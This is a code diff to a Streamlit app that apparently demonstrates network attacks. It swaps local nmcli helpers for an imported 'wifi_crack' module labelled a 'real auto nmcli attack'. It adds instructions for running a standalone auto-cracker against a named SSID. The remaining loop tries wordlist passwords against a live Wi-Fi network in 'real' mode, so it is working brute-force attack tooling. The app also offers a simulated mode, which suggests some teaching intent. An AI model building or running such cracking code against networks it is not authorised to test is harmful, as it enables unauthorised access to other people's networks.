@@ -35,6 +35,7 @@ import streamlit as st
 
 import crypto_core                                   # noqa: E402
 import stream_proto as sp                            # noqa: E402
+import wifi_crack                                    # noqa: E402  (real auto nmcli attack)
 from live_engine import MitmEngine, SD_OK, SD_ERR    # noqa: E402
 from gui_common import inject_css, level_bar, pill   # noqa: E402
 
@@ -164,21 +165,6 @@ def scan_lan(timeout=3):
                   key=lambda e: tuple(int(x) for x in e["ip"].split(".")))
 
 
-def connect_wifi(ssid, pw):
-    try:
-        p = subprocess.run(["nmcli", "-w", "15", "dev", "wifi", "connect", ssid,
-                            "password", pw], capture_output=True, text=True, timeout=25)
-        out = (p.stdout or "") + (p.stderr or "")
-        ok = p.returncode == 0 and ("successfully" in out.lower() or "activated" in out.lower())
-        return ok, out.strip() or f"(nmcli exited {p.returncode})"
-    except FileNotFoundError:
-        return False, "nmcli not found"
-    except subprocess.TimeoutExpired:
-        return False, "connection attempt timed out"
-    except Exception as exc:  # noqa: BLE001
-        return False, str(exc)
-
-
 def load_wordlist():
     """Passwords in EXACT file order — line N is the Nth password the attack tries.
     No reordering, no auto-appended entries: what you put on line 5 is attempt #5."""
@@ -187,22 +173,6 @@ def load_wordlist():
             return [ln.strip() for ln in f if ln.strip()]
     except FileNotFoundError:
         return ["123456", "password", "12345678", "qwerty"]
-
-
-def try_connect(ssid, pw, wait=8):
-    """One real nmcli connection attempt. Returns (connected, short_message)."""
-    try:
-        p = subprocess.run(["nmcli", "-w", str(wait), "dev", "wifi", "connect", ssid,
-                            "password", pw], capture_output=True, text=True, timeout=wait + 5)
-        out = ((p.stdout or "") + (p.stderr or "")).strip().lower()
-        ok = p.returncode == 0 and ("successfully" in out or "activated" in out)
-        return ok, out.splitlines()[-1] if out else f"(nmcli exited {p.returncode})"
-    except FileNotFoundError:
-        return False, "nmcli not found"
-    except subprocess.TimeoutExpired:
-        return False, "timed out"
-    except Exception as exc:  # noqa: BLE001
-        return False, str(exc)
 
 
 # ---------------------------------------------------------------------------
@@ -291,6 +261,12 @@ with tab0:
              "the animation (use it with no AP around, or to rehearse).")
     real = mode.startswith("🔴")
 
+    st.info("💡 **For a hands-off run of the WHOLE list** (doesn't freeze the browser), run "
+            "the standalone auto-cracker in a terminal — it tries every password in order and "
+            "stops the moment one connects:\n\n"
+            f"```bash\ncd live\nuv run python wifi_crack.py --scan            # list networks\n"
+            f"uv run python wifi_crack.py \"{ssid or '<SSID>'}\"      # attack it automatically\n```")
+
     cset = st.columns(2)
     n_try = cset[0].number_input("How many to try (from line 1)", min_value=1,
                                  max_value=len(words), value=min(50, len(words)), step=10,
@@ -309,7 +285,7 @@ with tab0:
         ph = st.empty(); start = time.time(); recent = []; found = None
         for i, pw in enumerate(subset, 1):
             if real:
-                ok, msg = try_connect(ssid, pw)
+                ok, msg = wifi_crack.try_password(ssid, pw)   # cleans stale profile each try
             else:
                 ok, msg = (known.strip() != "" and pw == known.strip()), "simulated"
                 time.sleep(0.15)
